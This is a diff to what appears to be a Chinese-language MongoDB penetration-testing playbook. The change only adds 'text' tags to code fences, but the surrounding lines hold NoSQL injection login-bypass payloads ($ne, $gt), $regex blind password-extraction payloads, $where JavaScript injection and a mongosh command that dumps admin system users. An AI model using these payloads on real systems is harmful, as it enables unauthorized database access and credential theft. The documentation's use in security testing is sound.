@@ -99,7 +99,7 @@ msf> run
 
 ## Phase 3: 攻击决策树
 
-```
+```text
 连接成功？
 ├─ 无认证 → 数据库枚举 + mongodump 全量导出 (Phase 5)
 ├─ Web 应用 NoSQL 注入
@@ -133,7 +133,7 @@ mongosh --host TARGET --port 27017 --eval "use admin; db.system.users.find().for
 
 ### 4.1 登录绕过
 
-```
+```text
 # HTTP POST（JSON 格式）
 {"username": {"$ne": ""}, "password": {"$ne": ""}}
 {"username": {"$gt": ""}, "password": {"$gt": ""}}
@@ -146,7 +146,7 @@ username=admin&password[$regex]=.*
 
 ### 4.2 数据提取（$regex 盲注模式）
 
-```
+```text
 # 逐字符猜解密码
 {"username": "admin", "password": {"$regex": "^a"}}
 {"username": "admin", "password": {"$regex": "^ab"}}
@@ -156,7 +156,7 @@ username=admin&password[$regex]=.*
 
 ### 4.3 JavaScript 注入
 
-```
+```text
 # $where 条件注入
 {"$where": "this.username == 'admin' && this.password == 'secret'"}
 
